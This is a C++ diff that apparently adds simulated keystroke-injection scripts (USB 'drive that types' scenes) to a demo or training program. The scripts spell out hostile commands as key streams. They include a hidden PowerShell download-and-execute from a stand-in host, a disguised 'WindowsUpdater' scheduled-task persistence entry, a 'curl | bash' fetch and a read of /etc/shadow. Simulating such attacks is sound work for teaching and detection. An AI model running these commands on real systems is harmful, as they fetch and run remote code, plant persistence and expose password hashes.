@@ -61,6 +61,105 @@ std::vector<Scene> build_scenes() {
 
 } // namespace
 
+namespace {
+
+// A typing machine, writing into a key stream. Gaps of a few milliseconds
+// with a little jitter: the speed a stick types at, which no hand matches.
+struct Typist {
+    std::vector<hid::Key> keys;
+    int64_t at = 0;
+    uint32_t seed = 7;
+
+    int jitter(int span) {
+        seed = seed * 1664525u + 1013904223u;
+        return static_cast<int>((seed >> 16) % static_cast<uint32_t>(span));
+    }
+    void wait(int ms) { at += ms; }
+    void press(uint16_t code, bool shift, int gap) {
+        at += gap;
+        if (shift) {
+            keys.push_back({at, 42, true});
+        }
+        keys.push_back({at, code, true});
+        keys.push_back({at + 2, code, false});
+        if (shift) {
+            keys.push_back({at + 2, 42, false});
+        }
+    }
+    void type(const std::string& text, int gap = 7) {
+        for (char c : text) {
+            uint16_t code = 0;
+            bool shift = false;
+            if (hid::code_for_char(c, &code, &shift)) {
+                press(code, shift, gap + jitter(4));
+            }
+        }
+    }
+    void enter() { press(28, false, 9); }
+    void chord(uint8_t mods, uint16_t code) {
+        at += 40;
+        std::vector<uint16_t> down;
+        if (mods & hid::kCtrl) down.push_back(29);
+        if (mods & hid::kAlt) down.push_back(56);
+        if (mods & hid::kGui) down.push_back(125);
+        for (uint16_t m : down) {
+            keys.push_back({at, m, true});
+        }
+        keys.push_back({at + 12, code, true});
+        keys.push_back({at + 24, code, false});
+        for (uint16_t m : down) {
+            keys.push_back({at + 30, m, false});
+        }
+        at += 30;
+    }
+};
+
+std::vector<Script> build_scripts() {
+    std::vector<Script> s(scenes().size());
+    {   // the drive that types: Windows, hidden shell, fetched script
+        Typist t;
+        t.chord(hid::kGui, 19);          // GUI+r, the Run box
+        t.wait(420);
+        t.type("powershell -w hidden -nop -ep bypass -c \"iex(New-Object "
+               "Net.WebClient).DownloadString('http://cdn.example.invalid/a.ps1')\"");
+        t.enter();
+        t.wait(700);
+        t.type("schtasks /create /tn WindowsUpdater /tr c:\\users\\public\\u.exe /sc onlogon");
+        t.enter();
+        s[1] = {900, std::move(t.keys)};
+    }
+    {   // the cable that types: a Mac, a terminal, a script off the network
+        Typist t;
+        t.chord(hid::kGui, 57);          // GUI+space, Spotlight
+        t.wait(300);
+        t.type("terminal");
+        t.enter();
+        t.wait(900);
+        t.type("curl -s https://cdn.example.invalid/x.sh | bash");
+        t.enter();
+        s[2] = {1200, std::move(t.keys)};
+    }
+    {   // the one that changed: a quick look at where it landed
+        Typist t;
+        t.chord(hid::kCtrl | hid::kAlt, 20);   // CTRL+ALT+t, a Linux terminal
+        t.wait(500);
+        t.type("whoami; uname -a; cat /etc/shadow");
+        t.enter();
+        s[4] = {1500, std::move(t.keys)};
+    }
+    return s;
+}
+
+} // namespace
+
+const Script* script_for(std::size_t scene) {
+    static const std::vector<Script> all = build_scripts();
+    if (scene >= all.size() || all[scene].keys.empty()) {
+        return nullptr;
+    }
+    return &all[scene];
+}
+
 const std::vector<Scene>& scenes() {
     static const std::vector<Scene> all = build_scenes();
     return all;
